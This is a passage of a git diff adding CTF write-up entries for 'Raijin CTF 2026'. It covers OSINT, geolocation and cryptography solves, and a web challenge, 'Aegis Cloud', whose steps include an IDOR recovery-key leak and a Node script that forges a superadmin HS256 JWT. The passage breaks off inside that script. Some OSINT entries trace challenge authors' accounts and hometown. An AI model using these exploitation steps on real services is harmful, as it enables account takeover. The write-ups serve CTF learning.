@@ -1,5 +1,961 @@
 export const writeups = [
   {
+    id: 'raijinctf-2026-insanity-ii',
+    slug: 'raijinctf-2026-insanity-ii',
+    title: 'Raijin CTF 2026 - INSANITY II',
+    platform: 'Raijin CTF 2026',
+    category: 'Insanity / OSINT',
+    difficulty: 'Hard',
+    date: 'Dec 2026',
+    readTime: '7 min read',
+    os: 'Discord / JSON Logs',
+    osLabel: 'CHALLENGE ARTIFACTS',
+    ip: 'OSINT / Data Correlation',
+    ipLabel: 'ENVIRONMENT',
+    status: 'Solved',
+    tags: ['Raijin CTF 2026', 'Insanity', 'OSINT', 'Base65536', 'ROT8000', 'Discord', 'JSON'],
+    excerpt: 'Decoding a Base65536-encoded Discord bio to find a hidden server, correlating carbon-book.json, disconnects.json, and coin-return.json, and decoding the final ROT8000 message.',
+    userFlag: 'RAIJIN{how_are_you?}',
+    userFlagLabel: 'FLAG',
+    rootFlag: null,
+    content: [
+      {
+        type: 'heading',
+        text: '1. Original Challenge Description'
+      },
+      {
+        type: 'paragraph',
+        text: 'Mai — the coin has a scratch across the emperor\'s face. I kept its sleeve: AC91 38FF 02. The carbon book tells you which call it paid for. Everyone at the desk borrowed your name that winter. I wrote down the line that actually went dead. Your last direct reply on that ticket before you hung up is the one I want to keep. P.S. Your old dial still sticks halfway round. Someone scratched VIII followed by three zeroes into the brass. — Ren'
+      },
+      {
+        type: 'code',
+        code: `Event:     Raijin CTF 2026
+Challenge: INSANITY II
+Category:  Insanity
+Points:    300
+Author:    Carmellia (Torii)`
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-insanity-ii-challenge-page.png',
+        caption: 'INSANITY II challenge page on Raijin CTF 2026'
+      },
+      {
+        type: 'heading',
+        text: '2. Finding the Hidden Discord Server'
+      },
+      {
+        type: 'paragraph',
+        text: 'After going in circles using only the challenge text, I checked the Discord profile of the challenge author, Carmellia (Torii), and noticed a strange Unicode string in their bio: 𓉨𒅴潳搯鹤顳𓁯捤鱧茯砵ꕈ𒅖蕴.'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-insanity-ii-discord-bio.png',
+        caption: 'Author Discord profile (Torii) with Base65536-encoded bio'
+      },
+      {
+        type: 'paragraph',
+        text: 'Decoding the bio with Base65536 revealed a Discord invite link: https://discord.gg/N5CHmVptP. Joining the server revealed a small 4-member server containing channels (#night-desk, #records, #discord-logs) with the challenge JSON files.'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-insanity-ii-base65536.jpg',
+        caption: 'Base65536 decoding the Discord bio to https://discord.gg/N5CHmVptP'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-insanity-ii-server-channels.png',
+        caption: 'Hidden Discord server channels'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-insanity-ii-night-desk.png',
+        caption: 'Ren’s note posted by Torii inside #night-desk'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-insanity-ii-discord-logs.png',
+        caption: 'JSON log files inside #discord-logs'
+      },
+      {
+        type: 'heading',
+        text: '3. Correlating the Discord JSON Files'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/carbon-book.json',
+        name: 'carbon-book.json',
+        label: 'Download carbon-book.json (Session-to-Ticket Mapping)'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/disconnects.json',
+        name: 'disconnects.json',
+        label: 'Download disconnects.json (Voice Disconnection Events)'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/coin-return.json',
+        name: 'coin-return.json',
+        label: 'Download coin-return.json (Ticket Replies)'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/lost-property.json',
+        name: 'lost-property.json',
+        label: 'Download lost-property.json'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/night-window.json',
+        name: 'night-window.json',
+        label: 'Download night-window.json'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/platform-zero.json',
+        name: 'platform-zero.json',
+        label: 'Download platform-zero.json'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/quiet-car.json',
+        name: 'quiet-car.json',
+        label: 'Download quiet-car.json'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/switchboard.json',
+        name: 'switchboard.json',
+        label: 'Download switchboard.json'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/dial-tone.json',
+        name: 'dial-tone.json',
+        label: 'Download dial-tone.json'
+      },
+      {
+        type: 'file',
+        src: '/assets/insanity-ii/last-train.json',
+        name: 'last-train.json',
+        label: 'Download last-train.json'
+      },
+      {
+        type: 'paragraph',
+        text: 'Converting AC91 38FF 02 to lowercase without spaces gives ac9138ff02. Searching carbon-book.json mapped this session to ticket 1480000000725614592.'
+      },
+      {
+        type: 'code',
+        code: `{ "session": "ac9138ff02", "ticket": "1480000000725614592", "stamp": "carbon" }`
+      },
+      {
+        type: 'paragraph',
+        text: 'Searching disconnects.json for ac9138ff02 identified the user who disconnected (user_id: 1480000000079691776, event_id: 1480000127846580224).'
+      },
+      {
+        type: 'code',
+        code: `{ "event": "VOICE_DISCONNECT", "user_id": "1480000000079691776", "event_id": "1480000127846580224", "session": "ac9138ff02" }`
+      },
+      {
+        type: 'paragraph',
+        text: 'Filtering coin-return.json for message_reference 1480000000725614592, author_id 1480000000079691776, and type "reply" before the disconnect event yielded:'
+      },
+      {
+        type: 'code',
+        code: `{ "id": "1480000127842385920", "author_id": "1480000000079691776", "message_reference": "1480000000725614592", "type": "reply", "content": "籛籊籒籓籒籗粄籱籸粀籨籪类籮籨粂籸籾籈粆" }`
+      },
+      {
+        type: 'heading',
+        text: '4. Decoding with ROT8000'
+      },
+      {
+        type: 'paragraph',
+        text: 'The P.S. clue ("dial still sticks halfway round... VIII followed by three zeroes") pointed to ROT8000. Applying ROT8000 to 籛籊籒籓籒籗粄籱籸粀籨籪类籮籨粂籸籾籈粆 decoded the flag.'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-insanity-ii-rot8000.jpg',
+        caption: 'Decoding the ROT8000 ciphertext on dCode to reveal RAIJIN{how_are_you?}'
+      },
+      {
+        type: 'code',
+        code: `Final Flag: RAIJIN{how_are_you?}`
+      },
+      {
+        type: 'heading',
+        text: '5. Lessons Learned'
+      },
+      {
+        type: 'paragraph',
+        text: '• Check author profiles when stuck: The Base65536-encoded Discord bio was the entry point to the entire dataset.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Map narrative clues to data schemas: Each sentence in Ren’s note corresponded directly to carbon-book.json, disconnects.json, and coin-return.json.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Recognize Unicode encodings: Base65536 and ROT8000 both look like random CJK/Unicode blocks at first glance, so checking common Unicode ciphers saves time.'
+      }
+    ]
+  },
+  {
+    id: 'raijinctf-2026-can-you-found-me',
+    slug: 'raijinctf-2026-can-you-found-me',
+    title: 'Raijin CTF 2026 - Can You Found Me?',
+    platform: 'Raijin CTF 2026',
+    category: 'OSINT',
+    difficulty: 'Easy',
+    date: 'Dec 2026',
+    readTime: '5 min read',
+    os: 'X / Web / YouTube',
+    osLabel: 'CHALLENGE ARTIFACTS',
+    ip: 'OSINT Trail',
+    ipLabel: 'ENVIRONMENT',
+    status: 'Solved',
+    tags: ['Raijin CTF 2026', 'OSINT', 'Social Media', 'Web', 'YouTube'],
+    excerpt: 'An OSINT trail starting from the challenge author’s X post ("i forgot my TLD leonel."), leading to leonel.lol/flag.txt, The Fray’s "You Found Me" on YouTube, and a matching comment by @ruur1337.',
+    userFlag: 'RAIJIN{y0u_f0und_m3}',
+    userFlagLabel: 'FLAG',
+    rootFlag: null,
+    content: [
+      {
+        type: 'heading',
+        text: '1. Challenge Description'
+      },
+      {
+        type: 'paragraph',
+        text: 'Something was posted. Something was found. An author posted something on their X account. At first glance, it looks like an ordinary post, but there may be more to it than meets the eye. Good luck!'
+      },
+      {
+        type: 'code',
+        code: `Challenge: Can you found me?
+Category:  OSINT
+Points:    150
+Author:    ruur`
+      },
+      {
+        type: 'heading',
+        text: '2. Identifying the Author on X'
+      },
+      {
+        type: 'paragraph',
+        text: 'Searching for the challenge author, Leonel Obina (ruur), led to his X account @ruur_ph, where a pinned post read: "i forgot my TLD 🤦‍♂️ leonel."'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-can-you-found-me-x-profile.png',
+        caption: 'Author X profile (@ruur_ph)'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-can-you-found-me-x-post.png',
+        caption: 'Pinned X post hinting at a missing TLD for "leonel."'
+      },
+      {
+        type: 'heading',
+        text: '3. Discovering leonel.lol & /flag.txt'
+      },
+      {
+        type: 'paragraph',
+        text: 'Guessing the missing TLD led to https://leonel.lol/, Leonel Obina’s portfolio website. Exploring common paths and files on the domain uncovered https://leonel.lol/flag.txt, which returned the plain text: "you found me lyrics".'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-can-you-found-me-website.png',
+        caption: 'Portfolio site discovered at leonel.lol'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-can-you-found-me-flag-txt.png',
+        caption: 'Contents of https://leonel.lol/flag.txt'
+      },
+      {
+        type: 'heading',
+        text: '4. Investigating the YouTube Comments'
+      },
+      {
+        type: 'paragraph',
+        text: 'Searching "you found me lyrics" led to The Fray — You Found Me on YouTube (youtube.com/watch?v=ie1s-nGJUdQ). In the comment section, the author’s account @ruur1337 had commented: "you found me".'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-can-you-found-me-youtube-comment.png',
+        caption: 'Comment by @ruur1337 on The Fray — You Found Me'
+      },
+      {
+        type: 'heading',
+        text: '5. Deriving the Flag'
+      },
+      {
+        type: 'paragraph',
+        text: 'Converting the repeated phrase "you found me" into leetspeak (y0u_f0und_m3) and wrapping it in the Raijin flag format produced the accepted flag.'
+      },
+      {
+        type: 'code',
+        code: `Final Flag: RAIJIN{y0u_f0und_m3}`
+      },
+      {
+        type: 'heading',
+        text: '6. Lessons Learned'
+      },
+      {
+        type: 'paragraph',
+        text: '• Investigate the credited author: The author’s social media accounts may contain the first clue.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Pay attention to unusual wording & TLDs: Even a short post ("i forgot my TLD leonel.") can point toward an entirely different resource.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Explore website paths: Not all useful information is linked from the homepage; checking common files like /flag.txt can reveal hidden challenge resources.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Follow repeated phrases & don’t overcomplicate: The same words appearing in the challenge title, a text file, a song, and a social media comment may be the answer itself.'
+      }
+    ]
+  },
+  {
+    id: 'raijinctf-2026-stone-garden',
+    slug: 'raijinctf-2026-stone-garden',
+    title: 'Raijin CTF 2026 - Stone Garden',
+    platform: 'Raijin CTF 2026',
+    category: 'Cryptography',
+    difficulty: 'Hard',
+    date: 'Dec 2026',
+    readTime: '8 min read',
+    os: 'chall.py',
+    osLabel: 'CHALLENGE ARTIFACTS',
+    ip: 'Offline / SageMath / LLL',
+    ipLabel: 'ENVIRONMENT',
+    status: 'Solved',
+    tags: ['Raijin CTF 2026', 'Cryptography', 'LLL', 'CRT', 'Finite Fields', 'Lattice'],
+    excerpt: 'Recovering a 16-coefficient polynomial over F_p[x]/(h(x)) raised to 2^20 by factoring h(x) into degree 2, 3, 4, 7 components, exploiting base-field roots of unity to form a 4D subspace, and applying LLL lattice reduction.',
+    userFlag: 'RAIJIN{lll_pruN3s_th3_2^20_r00ts_0v3r_CRT_f1elds}',
+    userFlagLabel: 'FLAG',
+    rootFlag: null,
+    content: [
+      {
+        type: 'heading',
+        text: '1. Challenge Description'
+      },
+      {
+        type: 'paragraph',
+        text: 'Somewhere beyond the reach of ordinary sight, an old wanderer leaves fleeting patterns upon an endless bed of stone. Each mark carries a meaning of its own, yet none may exist independently of the ancient laws governing the garden. Find the voice that speaks plainly, and the message will reveal itself.'
+      },
+      {
+        type: 'code',
+        code: `Event:       Raijin CTF 2026
+Challenge:   Stone Garden
+Category:    Cryptography
+Points:      200
+Author:      kuroshiro
+Attachment:  chall.py`
+      },
+      {
+        type: 'file',
+        src: '/assets/stone-garden-chall.py',
+        name: 'chall.py',
+        label: 'Download chall.py (Challenge Artifact)'
+      },
+      {
+        type: 'heading',
+        text: '2. Understanding the Challenge'
+      },
+      {
+        type: 'paragraph',
+        text: 'The provided Python file contains the mathematical parameters required to recover a hidden polynomial f(x) with 16 coefficients satisfying f(x)^(2^20) ≡ g(x) (mod h(x)) over F_p, where p = STONE is a 256-bit prime, RAKE gives h(x), RESIDUE gives g(x), and EXP_LOG = 20.'
+      },
+      {
+        type: 'paragraph',
+        text: 'Each coefficient c_i = int(secret[4i:4i+4]) encodes 4 big-endian bytes of the 64-byte zero-padded secret, so 0 <= c_i < 2^32. The recovered secret must also match the SHA-256 commitment f3fec6b660a8fd1e5518d8c4c8ef9bf01e6c04fb0dafa37a3aa3deef396a0e2d.'
+      },
+      {
+        type: 'heading',
+        text: '3. Factoring the Modulus & Root Ambiguity'
+      },
+      {
+        type: 'paragraph',
+        text: 'Factoring the degree-16 polynomial h(x) over F_p reveals four irreducible components q_2(x), q_3(x), q_4(x), q_7(x) of degrees 2, 3, 4, and 7. By the Chinese Remainder Theorem, F_p[x]/(h) ≅ F_{p^2} × F_{p^3} × F_{p^4} × F_{p^7}.'
+      },
+      {
+        type: 'paragraph',
+        text: 'Because v_2(p - 1) = 32 >= 20, 2^20 divides p - 1, so each component has 2^20 possible roots—giving (2^20)^4 = 2^80 total combinations. Crucially, all 2^20-th roots of unity already lie in the base field F_p.'
+      },
+      {
+        type: 'heading',
+        text: '4. 4D Subspace & LLL Lattice Reduction'
+      },
+      {
+        type: 'paragraph',
+        text: 'After recovering one arbitrary root r(x) by taking 20 successive square roots in each CRT component and recombining, every valid root lies in a 4-dimensional linear subspace over F_p spanned by r·e_2, r·e_3, r·e_4, r·e_7 (where e_i are the CRT idempotents).'
+      },
+      {
+        type: 'paragraph',
+        text: 'Computing a left nullspace basis H ∈ F_p^(12×16) of this 4D subspace gives 12 modular constraints H·c ≡ 0 (mod p). Since each coordinate satisfies 0 <= c_i < 2^32 (tiny compared to the 256-bit prime p), the secret vector is an unusually short vector in the 16-dimensional lattice Λ = { c ∈ Z^16 : H·c ≡ 0 (mod p) } of determinant p^12.'
+      },
+      {
+        type: 'paragraph',
+        text: 'Applying LLL lattice reduction exposes the short coefficient vector directly without enumerating any of the 2^80 roots.'
+      },
+      {
+        type: 'heading',
+        text: '5. Reconstructing the Secret & Flag'
+      },
+      {
+        type: 'code',
+        code: `secret_bytes = b"".join(int(c).to_bytes(4, "big") for c in coefficients)
+secret = secret_bytes.rstrip(b"\\x00")
+# SHA-256(secret) == f3fec6b660a8fd1e5518d8c4c8ef9bf01e6c04fb0dafa37a3aa3deef396a0e2d
+
+Final Flag: RAIJIN{lll_pruN3s_th3_2^20_r00ts_0v3r_CRT_f1elds}`
+      }
+    ]
+  },
+  {
+    id: 'raijinctf-2026-raijins-drumbeat',
+    slug: 'raijinctf-2026-raijins-drumbeat',
+    title: "Raijin CTF 2026 - Raijin's Drumbeat",
+    platform: 'Raijin CTF 2026',
+    category: 'Cryptography',
+    difficulty: 'Easy',
+    date: 'Dec 2026',
+    readTime: '6 min read',
+    os: 'runes.pdf (77.8 KB)',
+    osLabel: 'CHALLENGE ARTIFACTS',
+    ip: 'Offline / Crypto',
+    ipLabel: 'ENVIRONMENT',
+    status: 'Solved',
+    tags: ['Raijin CTF 2026', 'Cryptography', 'Futhorc', 'Progressive Shift', 'Trithemius'],
+    excerpt: 'Breaking a 568-rune Anglo-Saxon futhorc layered cipher in runes.pdf using index of coincidence to identify a step-1 progressive shift, alphabet reflection, and reversal.',
+    userFlag: 'RAIJIN{THUNDERBEYONDTHEGATE}',
+    userFlagLabel: 'FLAG',
+    rootFlag: null,
+    content: [
+      {
+        type: 'heading',
+        text: '1. Challenge Description'
+      },
+      {
+        type: 'paragraph',
+        text: 'A storm gathers over an old script. Raijin’s drums beat out a message, but only runes are left on the page, every one in its place. Listen past the thunder, keep every symbol, and the sky may tell you what it was saying.'
+      },
+      {
+        type: 'code',
+        code: `Event:       RAIJIN CTF 2026
+Name:        Raijin’s Drumbeat
+Points:      100
+Author:      kuroshiro
+Attachment:  runes.pdf (77.8 KB)
+Flag Format: RAIJIN{SECRETMESSAGE}`
+      },
+      {
+        type: 'file',
+        src: '/assets/runes.pdf',
+        name: 'runes.pdf',
+        label: 'Download runes.pdf (Challenge Artifact)'
+      },
+      {
+        type: 'heading',
+        text: '2. TL;DR'
+      },
+      {
+        type: 'paragraph',
+        text: 'The PDF holds 568 Old English futhorc runes in a layered cipher. Undoing it reveals a riddle whose last line is the flag candidate: RAIJIN{THUNDERBEYONDTHEGATE}.'
+      },
+      {
+        type: 'code',
+        code: `1. Map each rune to its index 0-28 in the futhorc alphabet.
+2. Subtract the rune's position i (0-based) from its index, mod 29 (progressive-shift, Trithemius-style with step 1).
+3. Reflect the alphabet: p = 28 - x (mod 29).
+4. Transliterate each index to Latin (TH, NG, EO, etc.) and read the result backwards.`
+      },
+      {
+        type: 'heading',
+        text: '3. Recon & Dead Ends'
+      },
+      {
+        type: 'paragraph',
+        text: 'The attachment is a one-page PDF of rune text with no images or hidden metadata. Extracting the text yields 568 runes in 29 distinct Anglo-Saxon futhorc symbols. Frequencies are nearly flat, ruling out a plain substitution cipher.'
+      },
+      {
+        type: 'paragraph',
+        text: 'The hint "keep every symbol" matters because each rune’s shift depends on its position, so dropping or reordering a single rune corrupts everything after it. Vigenère with thematic keys, fixed-period IC checks (1–40), and hill-climbing substitution searches all failed.'
+      },
+      {
+        type: 'heading',
+        text: '4. The Break: Progressive Shift & Alphabet Mapping'
+      },
+      {
+        type: 'paragraph',
+        text: 'Subtracting the rune’s position i (step 1) from its alphabet index and measuring the index of coincidence gave a sharp spike of 0.0652 (compared to 0.0335–0.0351 for steps 2–28), matching natural-language monoalphabetic IC. Word breaks in the PDF are purely decorative.'
+      },
+      {
+        type: 'paragraph',
+        text: 'After the shift, the most common symbol (index 10, ᛁ) makes up 80 of 568 runes (14%), matching E. Reflecting the alphabet maps index 10 to 18 (ᛖ, E), and reading the transliterated output in reverse produces clean English.'
+      },
+      {
+        type: 'heading',
+        text: '5. Solver & Decoded Text'
+      },
+      {
+        type: 'code',
+        code: `import subprocess, sys
+
+FUT = "ᚠᚢᚦᚩᚱᚳᚷᚹᚻᚾᛁᛂᛇᛈᛉᛋᛏᛒᛖᛗᛚᛝᛟᛞᚪᚫᚣᛡᛠ"
+LAT = ["F", "U", "TH", "O", "R", "C", "G", "W", "H", "N", "I", "J", "EO", "P",
+       "X", "S", "T", "B", "E", "M", "L", "NG", "OE", "D", "A", "AE", "Y", "IA", "EA"]
+
+text = subprocess.run(["pdftotext", sys.argv[1], "-"], capture_output=True, text=True).stdout
+runes = [c for c in text if c in FUT]                      # whitespace dropped
+plain = [(28 - (FUT.index(c) - i)) % 29 for i, c in enumerate(runes)]
+print(len(runes), "runes")
+print("".join(LAT[p] for p in reversed(plain)).lower())    # reverse runes, then transliterate`
+      },
+      {
+        type: 'paragraph',
+        text: 'Segmented output: "thunder’s drum utters in tongues no mortal ear may hold. a gate of storm and flame stands where three winds meet, and only the blind see its hinge. count the beats between lightning and silence. the seventh shall name a season reversed beneath the iron cloud. a mirror waits: say not your name, for the echo answers first. follow the falling note that never lands past the shrine, with no door to the coil where sky and earth trade breath. there the riddle folds into itself: what is heard but never sounds, what is feared but never wounds. raijin’s whisper turns the wheel. follow the eightfold path of resonance, and the final gate opens only to those who arrive without arriving. the answer rests in the pause between two thunderclaps. thunder beyond the gate"'
+      },
+      {
+        type: 'code',
+        code: `Final Flag: RAIJIN{THUNDERBEYONDTHEGATE}`
+      }
+    ]
+  },
+  {
+    id: 'raijinctf-2026-the-usual-place',
+    slug: 'raijinctf-2026-the-usual-place',
+    title: 'Raijin CTF 2026 - The Usual Place',
+    platform: 'Raijin CTF 2026',
+    category: 'OSINT / Geolocation',
+    difficulty: 'Medium',
+    date: 'Dec 2026',
+    readTime: '5 min read',
+    os: 'Image / EXIF / OSINT',
+    osLabel: 'CHALLENGE ARTIFACTS',
+    ip: 'OSINT / Geolocation',
+    ipLabel: 'ENVIRONMENT',
+    status: 'Solved',
+    tags: ['Raijin CTF 2026', 'OSINT', 'Geolocation', 'exiftool', 'Google Street View'],
+    excerpt: 'A geolocation OSINT challenge where stripped EXIF metadata and generic Central Luzon visual clues required pivoting to the challenge author’s hometown in San Felipe, Zambales to locate Cabangan Plaza.',
+    userFlag: 'RAIJIN{Cabangan,Zambales}',
+    userFlagLabel: 'FLAG',
+    rootFlag: null,
+    content: [
+      {
+        type: 'heading',
+        text: '1. Challenge Description'
+      },
+      {
+        type: 'paragraph',
+        text: 'Ren found the photograph in an envelope marked in case you forget. On the back, in Mai’s handwriting, someone had added a single line: "You’ll get there before the shade does." He turned it over again. It was the only picture in the roll she’d bothered to print. Where was he supposed to wait?'
+      },
+      {
+        type: 'code',
+        code: `Category:    OSINT / Geolocation
+Points:      300
+Solves:      8 (at time of viewing)
+Author:      Caramellia
+Flag Format: RAIJIN{town,province}`
+      },
+      {
+        type: 'paragraph',
+        text: 'The challenge came with one attached image (IMG_20240426_125452_1.jpg) and nothing else: no coordinates, no extra files, and no hints beyond the story text. The photo shows a blue Mitsubishi Lancer ("Itlog" generation) with gold wheels and "Evolution III" side decals parked along a road next to a green-painted fence, with sidecar tricycles, a public plaza, and large mango trees shading the sidewalk under bright midday sun.'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-the-usual-place-challenge.jpg',
+        caption: 'Original challenge image (IMG_20240426_125452_1.jpg) provided for The Usual Place'
+      },
+      {
+        type: 'heading',
+        text: '2. TL;DR'
+      },
+      {
+        type: 'code',
+        code: `1. The image has no usable metadata, so visual clues only pointed to Central Luzon.
+2. Guessing towns by their look was too vague, so I pivoted to the challenge author.
+3. The author turned out to be from San Felipe, Central Luzon, which is in Zambales.
+4. Checking neighbouring towns of San Felipe in Zambales one by one matched Cabangan.
+5. Flag: RAIJIN{Cabangan,Zambales}`
+      },
+      {
+        type: 'heading',
+        text: '3. Step 1: Checking the File & Reading the Image'
+      },
+      {
+        type: 'paragraph',
+        text: 'Running exiftool on the original file returned only Software: Google with no GPS data or camera model. The filename IMG_20240426_125452_1.jpg decoded to a capture date of April 26, 2024 at 12:54:52 PM, explaining the harsh midday light and short shadows.'
+      },
+      {
+        type: 'paragraph',
+        text: 'Visual clues in the photo—enclosed sidecar tricycles, green concrete posts with black iron bars, a municipal plaza with a pool/fountain and playground arch, large mango trees overhanging the sidewalk, and a wide paved shoulder—pointed to a town plaza along a national or provincial highway in Luzon, likely shot from a moving bus or van.'
+      },
+      {
+        type: 'heading',
+        text: '4. Step 2: Dead Ends & Pivoting to the Author'
+      },
+      {
+        type: 'paragraph',
+        text: 'Initial guesses in Pangasinan (Bayambang, Malasiqui, Mangaldan), Olongapo, Laguna, and Cavite were all wrong because the visual clues fit hundreds of towns across Luzon.'
+      },
+      {
+        type: 'paragraph',
+        text: 'Since the image had no more to give, I pivoted to the challenge author, Caramellia. Looking into the author’s background revealed they are from San Felipe, Central Luzon, Philippines.'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-the-usual-place-author.jpg',
+        caption: 'Author OSINT confirming Caramellia is based in San Felipe, Central Luzon, Philippines'
+      },
+      {
+        type: 'heading',
+        text: '5. Step 3: From San Felipe to Cabangan'
+      },
+      {
+        type: 'paragraph',
+        text: 'San Felipe is in Zambales along the coastal national highway (Olongapo–Bugallon Road), which runs through San Marcelino, San Felipe, Cabangan, Botolan, and Iba. Checking neighbouring towns of San Felipe one by one on Google Street View—comparing the green fence with green posts, mango trees, fountain/pool structure, and tricycles at the curb—matched Cabangan, directly north of San Felipe.'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-the-usual-place-zambales-towns.jpg',
+        caption: 'List of municipalities in Zambales used to narrow down neighbouring towns around San Felipe'
+      },
+      {
+        type: 'code',
+        code: `Final Flag: RAIJIN{Cabangan,Zambales}`
+      },
+      {
+        type: 'heading',
+        text: '6. Lessons Learned'
+      },
+      {
+        type: 'paragraph',
+        text: '• Check metadata first, but don’t depend on it: Challenge images are often stripped, though the filename can still give a date and time.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Visual clues narrow the region, not the town: Mango trees, tricycles, and green fences fit most of Luzon.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Pivot to the author when the image runs dry: The author’s hometown (San Felipe, Zambales) was the clue that unlocked the challenge.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Work outward from a confirmed anchor: Checking neighbouring towns along the same highway (Olongapo–Bugallon Road) quickly matched Cabangan.'
+      }
+    ]
+  },
+  {
+    id: 'raijinctf-2026-aegis-cloud',
+    slug: 'raijinctf-2026-aegis-cloud',
+    title: 'Raijin CTF 2026 - Aegis Cloud',
+    platform: 'Raijin CTF 2026',
+    category: 'Web Exploitation',
+    difficulty: 'Medium',
+    date: 'Dec 2026',
+    readTime: '6 min read',
+    os: 'Web Application / API',
+    osLabel: 'CHALLENGE ARTIFACTS',
+    ip: 'Graybox / Port 8001',
+    ipLabel: 'ENVIRONMENT',
+    status: 'Solved',
+    tags: ['Raijin CTF 2026', 'Web Exploitation', 'IDOR', 'JWT', 'Privilege Escalation'],
+    excerpt: 'A graybox web exploitation challenge involving an exposed account lookup IDOR vulnerability, recovery key extraction, and HS256 JWT forgery to escalate privileges to superadmin.',
+    userFlag: 'RAIJIN{40b45825-6299-40ee-a098-513fb4f44964}',
+    userFlagLabel: 'FLAG',
+    rootFlag: null,
+    content: [
+      {
+        type: 'heading',
+        text: '1. Challenge Description'
+      },
+      {
+        type: 'paragraph',
+        text: 'Ok so aegis security (pretend startup energy) spun up their "enterprise cloud platform" for us to break. graybox, you get one boring user account and then you\'re on your own.'
+      },
+      {
+        type: 'code',
+        code: `Category:     Web Exploitation
+Points:       300
+Author:       kuroshiro
+Username:     jordan.lee@northwind.io
+Password:     Summer2024!
+Initial Role: user
+Port:         8001`
+      },
+      {
+        type: 'paragraph',
+        text: 'The application presented itself as an enterprise cloud platform with document management, user accounts, organizations, support tickets, administrative functionality, and an internal document vault. The objective was to investigate the application, identify vulnerabilities, move beyond the privileges of the provided account, access the internal vault, and recover the flag.'
+      },
+      {
+        type: 'heading',
+        text: '2. Initial Reconnaissance'
+      },
+      {
+        type: 'paragraph',
+        text: 'The first step was to inspect the API documentation and discover what functionality was available.'
+      },
+      {
+        type: 'code',
+        code: `BASE='http://055b3fe5-35ea-4348-8c0a-d09a73d49089.ctf.raijin-ctf-2026.online:8001'
+
+curl -i "$BASE/api/v1/docs"`
+      },
+      {
+        type: 'paragraph',
+        text: 'The documentation identified several important endpoints:'
+      },
+      {
+        type: 'code',
+        code: `/api/v1/auth/token        Exchange a web session for a JWT
+/api/v1/users/me          Retrieve the current user
+/api/v1/users/search      Search organization users
+/api/v1/users/<id>        Retrieve an account by numeric ID
+/api/v1/admin/users       List all users
+/api/v1/admin/url-preview Generate a link preview
+/api/v1/internal/metrics  Internal monitoring endpoint
+/api/v1/flags/validate    Validate a submitted flag`
+      },
+      {
+        type: 'paragraph',
+        text: 'A particularly interesting section described an account lookup endpoint: "A regression in v1.4.2 loosened the check." The documentation also stated that /api/v1/users/<id> could return the complete account record, including its recovery key.'
+      },
+      {
+        type: 'heading',
+        text: '3. Discovering the Exposed Account Lookup (IDOR)'
+      },
+      {
+        type: 'paragraph',
+        text: 'After signing in with Jordan Lee\'s provided account, I retrieved a JWT through the browser Developer Tools console.'
+      },
+      {
+        type: 'code',
+        code: `(async () => {
+  const r = await fetch("/api/v1/auth/token");
+  const data = await r.json();
+
+  console.log("Status:", r.status);
+  console.log(data);
+})();`
+      },
+      {
+        type: 'paragraph',
+        text: 'The endpoint returned HTTP 200 and a JWT containing claims:'
+      },
+      {
+        type: 'code',
+        code: `{
+  "iss": "aegis-cloud",
+  "sub": 1,
+  "email": "jordan.lee@northwind.io",
+  "role": "user"
+}`
+      },
+      {
+        type: 'paragraph',
+        text: 'The next step was to query account ID 4:'
+      },
+      {
+        type: 'code',
+        code: `(async () => {
+  const auth = await fetch("/api/v1/auth/token")
+    .then(r => r.json());
+
+  const response = await fetch("/api/v1/users/4", {
+    headers: {
+      Authorization: \`Bearer \${auth.token}\`
+    }
+  });
+
+  const data = await response.json();
+
+  console.log("HTTP:", response.status);
+  console.log(data);
+})();`
+      },
+      {
+        type: 'paragraph',
+        text: 'The endpoint returned HTTP 200 for Lena Voss (lena.voss@aegis-security.io, role: superadmin, department: Platform) and exposed the account\'s recovery_key: mFqyloV2Zx0XIWIfC6hQdYOv1uVtOCrG. This exposed the secret used to derive Lena\'s JWT signing key (Broken Object-Level Authorization / IDOR).'
+      },
+      {
+        type: 'heading',
+        text: '4. Forging a Superadmin JWT'
+      },
+      {
+        type: 'paragraph',
+        text: 'The API documentation specified HS256 JWT authentication, and the monitoring endpoint disclosed that JWT signing keys were derived from each account\'s recovery key. I generated a new JWT using Lena\'s recovered key and an administrator role claim:'
+      },
+      {
+        type: 'code',
+        code: `const crypto = require("node:crypto");
+
+const recovery = "mFqyloV2Zx0XIWIfC6hQdYOv1uVtOCrG";
+
+const b64 = value =>
+  Buffer.from(value).toString("base64url");
+
+const header = b64(JSON.stringify({
+  alg: "HS256",
+  typ: "JWT"
+}));
+
+const payload = b64(JSON.stringify({
+  iss: "aegis-cloud",
+  sub: 4,
+  email: "lena.voss@aegis-security.io",
+  role: "superadmin",
+  iat: Math.floor(Date.now() / 1000),
+  exp: Math.floor(Date.now() / 1000) + 3600
+}));
+
